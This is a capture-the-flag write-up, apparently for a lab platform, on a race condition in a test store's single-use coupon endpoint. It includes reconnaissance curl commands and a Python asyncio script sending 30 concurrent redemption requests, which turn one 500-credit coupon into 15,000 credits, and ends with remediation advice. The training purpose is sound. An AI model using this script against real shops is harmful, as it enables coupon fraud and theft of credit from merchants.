@@ -1,0 +1,431 @@
+Flashsale
+
+
+# PixelMart — Coupon Redemption Race Condition (TOCTOU)
+
+## Challenge Overview
+
+| Attribute | Details |
+|---|---|
+| Platform | ThunderCipher |
+| Target | PixelMart |
+| Vulnerability | Race Condition |
+| CWE | CWE-362 — Concurrent Execution Using Shared Resource with Improper Synchronization |
+| Attack Type | Time-of-Check to Time-of-Use (TOCTOU) |
+| Severity | High |
+| Impact | Coupon reuse and unauthorized credit generation |
+| Objective | Purchase the Elite Badge and retrieve the flag |
+
+## 1. Introduction
+
+PixelMart is an online store that provides registered users with a single-use welcome coupon.
+
+Each newly registered account receives a coupon:
+
+- **Coupon:** `WELCOME500`
+- **Reward:** 500 credits
+- **Intended Usage:** One redemption per account
+- **Target Item:** Elite Badge
+- **Item Price:** 2,000 credits
+
+A normal coupon redemption provides only 500 credits, leaving the account 1,500 credits short of the required purchase amount.
+
+However, the challenge description revealed an interesting implementation detail: the server performs a 200ms fraud check before marking the coupon as used. More importantly, this operation is not protected by a database transaction.
+
+This immediately suggested a potential **Time-of-Check to Time-of-Use (TOCTOU) race condition**.
+
+The objective was to exploit this timing window to redeem the same coupon multiple times and accumulate enough credits to purchase the Elite Badge.
+
+## 2. Vulnerability Analysis
+
+The coupon redemption handler follows three logical operations:
+
+1. Read the coupon record and verify that `used = 0`.
+2. Perform a fraud check, introducing an approximately 200ms delay.
+3. Mark the coupon as used and add 500 credits to the user's balance.
+
+The problem is that these operations are not atomic.
+
+While the first request is waiting during the fraud check, additional requests can reach the same endpoint and read the coupon's original state.
+
+Since the first request has not yet updated the database, all concurrent requests may observe:
+
+```json
+{
+  "code": "WELCOME500",
+  "used": 0
+}
+```
+
+Each request therefore passes the validation check.
+
+When these requests eventually execute their update operations, multiple credit additions can occur even though the coupon is supposed to be single-use.
+
+### Attack Flow
+
+```text
+                 Concurrent Requests
+                         |
+          +--------------+--------------+
+          |              |              |
+       Request 1      Request 2      Request 3
+          |              |              |
+          v              v              v
+      Read used=0    Read used=0    Read used=0
+          |              |              |
+          v              v              v
+       Fraud Check   Fraud Check   Fraud Check
+        (200ms)       (200ms)       (200ms)
+          |              |              |
+          +--------------+--------------+
+                         |
+                         v
+                 Update Coupon State
+                      used = 1
+                         |
+                         v
+               Multiple Credit Additions
+                         |
+                         v
+                 Balance Manipulation
+```
+
+**Root cause:** The coupon validation and redemption operations are separated without appropriate synchronization.
+
+## 3. Reconnaissance and API Mapping
+
+The first step was to inspect the target's HTTP response and identify the available API endpoints.
+
+### Inspect HTTP Headers
+
+```bash
+curl -I http://192.168.5.113
+```
+
+### Retrieve the Root Endpoint
+
+```bash
+curl -s http://192.168.5.113 | jq
+```
+
+The application exposed the following endpoints:
+
+| Method | Endpoint | Purpose |
+|---|---|---|
+| POST | `/register` | Create a user account |
+| POST | `/login` | Authenticate a user |
+| POST | `/logout` | Terminate the session |
+| GET | `/balance` | View credits and coupons |
+| GET | `/shop` | List available products |
+| POST | `/redeem-coupon` | Redeem a coupon |
+| POST | `/buy-badge` | Purchase the Elite Badge |
+
+## 4. Account Registration and Authentication
+
+A fresh account was created to obtain a new welcome coupon.
+
+### Register an Account
+
+```bash
+curl -s -c cookies2.txt -X POST http://192.168.5.113/register \
+  -H "Content-Type: application/json" \
+  -d '{"username":"tanvi2","password":"Test1234!"}'
+```
+
+### Authenticate
+
+```bash
+curl -s -c cookies2.txt -X POST http://192.168.5.113/login \
+  -H "Content-Type: application/json" \
+  -d '{"username":"tanvi2","password":"Test1234!"}'
+```
+
+The `-c` option saves the session cookie into `cookies2.txt`, allowing authenticated requests to reuse the same session.
+
+## 5. Account State and Coupon Enumeration
+
+Before attempting exploitation, the account's initial state was checked.
+
+```bash
+curl -s -b cookies2.txt http://192.168.5.113/balance
+```
+
+### Response
+
+```json
+{
+  "coupons": [
+    {
+      "code": "WELCOME500",
+      "used": 0
+    }
+  ],
+  "credit": 0
+}
+```
+
+This confirmed:
+
+- Initial account balance: 0 credits.
+- Available coupon: `WELCOME500`.
+- Coupon status: Unused.
+- Expected redemption parameter: `code`.
+
+The account was ready for the race condition test.
+
+## 6. Exploitation — Concurrent Coupon Redemption
+
+### Why Sequential Requests Would Fail
+
+A normal Bash loop executing individual `curl` commands would wait for each response before sending the next request.
+
+Since the application introduces a 200ms delay, the first request would generally finish its redemption before the next sequential request arrives.
+
+To exploit the vulnerability, multiple requests needed to reach the vulnerable handler concurrently.
+
+### Exploitation Script
+
+Python's `asyncio` and `aiohttp` were used to send multiple concurrent HTTP POST requests.
+
+Create a file named `race.py`:
+
+```python
+import asyncio
+import aiohttp
+
+TARGET = "http://192.168.5.113/redeem-coupon"
+
+SESSION_COOKIE = "<SESSION_COOKIE_VALUE>"
+
+CONCURRENT_REQUESTS = 30
+
+
+async def redeem(session, i):
+
+    async with session.post(
+        TARGET,
+        json={"code": "WELCOME500"},
+        cookies={"session": SESSION_COOKIE}
+    ) as resp:
+
+        print(
+            f"[{i}] {resp.status} -> {await resp.text()}"
+        )
+
+
+async def main():
+
+    async with aiohttp.ClientSession() as session:
+
+        await asyncio.gather(
+            *(
+                redeem(session, i)
+                for i in range(CONCURRENT_REQUESTS)
+            )
+        )
+
+
+asyncio.run(main())
+```
+
+### Install Dependencies
+
+```bash
+pip install aiohttp --break-system-packages
+```
+
+### Execute the Exploit
+
+```bash
+python3 race.py
+```
+
+**Important:** The session cookie value must be extracted from the authenticated session in `cookies2.txt` and inserted into `SESSION_COOKIE`.
+
+The script launches 30 redemption requests concurrently using `asyncio.gather()`.
+
+This increases the probability that multiple requests will pass the coupon validation check before the database state changes.
+
+## 7. Exploitation Results
+
+The server returned multiple successful redemption responses.
+
+### Sample Output
+
+```text
+[18] 200 -> {"message":"Coupon redeemed! 500 credits added.","new_credit":13500}
+[21] 200 -> {"message":"Coupon redeemed! 500 credits added.","new_credit":14000}
+[20] 200 -> {"message":"Coupon redeemed! 500 credits added.","new_credit":14500}
+[23] 200 -> {"message":"Coupon redeemed! 500 credits added.","new_credit":15000}
+```
+
+Multiple successful responses indicated that the application accepted concurrent redemption attempts.
+
+### Verify the Account Balance
+
+```bash
+curl -s -b cookies2.txt http://192.168.5.113/balance
+```
+
+### Final Balance
+
+```json
+{
+  "coupons": [
+    {
+      "code": "WELCOME500",
+      "used": 1
+    }
+  ],
+  "credit": 15000,
+  "username": "tanvi2"
+}
+```
+
+The account now contained 15,000 credits, despite having received only one 500-credit coupon.
+
+**Result:** The single-use coupon restriction was successfully bypassed.
+
+## 8. Flag Retrieval
+
+With the account balance exceeding the required 2,000 credits, the next step was to purchase the Elite Badge.
+
+### Purchase Request
+
+```bash
+curl -s -b cookies2.txt -X POST http://192.168.5.113/buy-badge \
+  -H "Content-Type: application/json" \
+  -d '{"item":"elite"}'
+```
+
+### Server Response
+
+```json
+{
+  "flag": "[REDACTED]",
+  "item": "elite-badge",
+  "message": "Purchase successful! Welcome to PixelMart Elite!"
+}
+```
+
+The purchase succeeded, and the flag was retrieved and verified on the ThunderCipher platform.
+
+The actual flag has been intentionally withheld.
+
+## 9. Root Cause Analysis
+
+The vulnerability originated from improper synchronization of concurrent requests.
+
+The application performed the following logical operations independently:
+
+```sql
+-- Step 1: Check coupon status
+SELECT used FROM coupons WHERE code = ?;
+
+-- Step 2: Perform fraud check
+-- Approximately 200ms delay
+
+-- Step 3: Mark coupon as used
+UPDATE coupons SET used = 1 WHERE code = ?;
+
+-- Step 4: Add credits
+UPDATE users SET balance = balance + 500 WHERE id = ?;
+```
+
+The validation and state modification were not protected by a transaction or equivalent concurrency control.
+
+Consequently, multiple requests could read the same unused coupon state before any request committed its update.
+
+The application trusted a stale validation result and allowed multiple credit additions.
+
+## 10. Remediation
+
+There are multiple ways to prevent this vulnerability.
+
+### Solution 1: Database Transactions with Row-Level Locking
+
+Use a database transaction and lock the coupon record before validating its state.
+
+Example:
+
+```sql
+BEGIN;
+
+SELECT used
+FROM coupons
+WHERE code = ?
+FOR UPDATE;
+
+-- Validate that used = 0.
+-- Perform required fraud checks.
+
+UPDATE coupons
+SET used = 1
+WHERE code = ?;
+
+UPDATE users
+SET balance = balance + 500
+WHERE id = ?;
+
+COMMIT;
+```
+
+The transaction ensures that competing redemption requests cannot simultaneously process the same coupon record.
+
+The coupon validation, redemption, and balance modification should succeed or fail together.
+
+### Solution 2: Atomic Conditional Update
+
+Another approach is to move the validation condition directly into the database update.
+
+```sql
+UPDATE coupons
+SET used = 1
+WHERE code = ?
+AND used = 0;
+```
+
+The application must check the number of affected rows.
+
+- One affected row: Redemption successfully claimed.
+- Zero affected rows: Coupon was already used or unavailable.
+
+The credit addition must occur only when the conditional update succeeds, ideally within the same transaction.
+
+### Additional Security Recommendations
+
+- Enforce database-level consistency constraints.
+- Ensure coupon ownership is validated.
+- Apply idempotency controls where appropriate.
+- Avoid relying exclusively on application-level validation.
+- Test concurrent requests during security assessments.
+- Monitor unusual patterns of repeated coupon redemption.
+
+## 11. Key Takeaways
+
+This challenge demonstrates why concurrency-related vulnerabilities can be dangerous even in relatively simple business logic.
+
+Important lessons:
+
+1. A single-use restriction is ineffective without proper synchronization.
+2. Time delays can expose race-condition windows.
+3. Sequential testing may fail to identify concurrency vulnerabilities.
+4. Concurrent requests can expose inconsistent database states.
+5. Atomic database operations are essential for financial and transactional workflows.
+
+**The main lesson:** Security-sensitive operations must be atomic. Checking a condition and modifying the corresponding resource must not be treated as independent operations when concurrent requests are possible.
+
+---
+
+## References
+
+- [CWE-362 — Concurrent Execution Using Shared Resource with Improper Synchronization](https://cwe.mitre.org/data/definitions/362.html)
+- [CWE-367 — Time-of-check Time-of-use (TOCTOU) Race Condition](https://cwe.mitre.org/data/definitions/367.html)
+- [PortSwigger — Race Conditions](https://portswigger.net/web-security/race-conditions)
+- [OWASP — Business Logic Security](https://owasp.org/www-community/attacks/Business_logic_vulnerability)
+
+**Challenge Status:** Successfully Solved
+
+**Vulnerability:** TOCTOU Race Condition
+
+**Final Impact:** Single-use coupon restriction bypassed, unauthorized credit generation, and successful Elite Badge purchase.
